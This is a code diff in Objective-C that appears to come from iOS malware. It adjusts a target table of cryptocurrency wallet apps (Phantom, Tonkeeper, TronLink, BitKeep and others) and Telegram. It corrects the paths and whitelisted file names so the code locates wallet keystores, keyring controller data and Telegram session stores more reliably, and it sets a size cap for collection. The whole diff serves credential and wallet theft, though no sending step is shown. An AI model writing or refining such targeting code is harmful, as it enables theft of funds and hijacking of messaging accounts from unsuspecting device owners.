@@ -140,7 +140,7 @@
         @"auth_extract.sqlite", @"baddresses.sqlite", @"bcoinaddressinfos.db",
         @"bcoins.sqlite", @"bitkeep.db", @"label.sqlite3", @"main.sqlite3",
         @"mmkv_backup.db", @"simplestorage.db", @"tronlinkdata.sqlite",
-        @"tronlinkgrdbdata.sqlite", @"wallet", @"persist-keyringcontroller",
+        @"tronlinkgrdbdata.sqlite", @"application support/wallet", @"persist-keyringcontroller",
         @"persist-accountscontroller", @"app.phantom.plist", @"com.bitget.bitkeep.plist",
         @"com.bitget.wallet.plist", @"com.bitkeep.os.plist", @"com.bitpie.wallet.plist",
         @"com.okex.apm.db", @"keystore", @"walletsv2", @"persiststore",
@@ -164,7 +164,8 @@
                              fuzzyIDs:@[@"phantom"]
                                 paths:@[@"Documents/App.phantom.plist"]
                       wholeContainer:NO];
-    phantom.whitelistNames = @[@"app.phantom.plist", @"keystore", @"wallet"];
+    phantom.whitelistNames = @[@"app.phantom.plist", @"keystore",
+                               @"documents/wallet", @"application support/wallet"];
 
     WQLTarget *tonkeeper = [self target:@"Tonkeeper"
                               bundleIDs:@[@"com.tonkeeper.ios", @"com.tonkeeper.app"]
@@ -242,7 +243,7 @@
                              fuzzyIDs:@[]
                                 paths:@[@"Documents/telegram-data",
                                         @"Library/Application Support/telegram-data",
-                                        @"Library/Application Support/account-metadata"]
+                                        @"Documents/accounts-metadata"]
                       wholeContainer:NO];
     telegram.whitelistNames = @[@"postbox", @"accounts-metadata", @"auth_extract.sqlite"];
     telegram.maxBytes = 96ULL * 1024 * 1024;
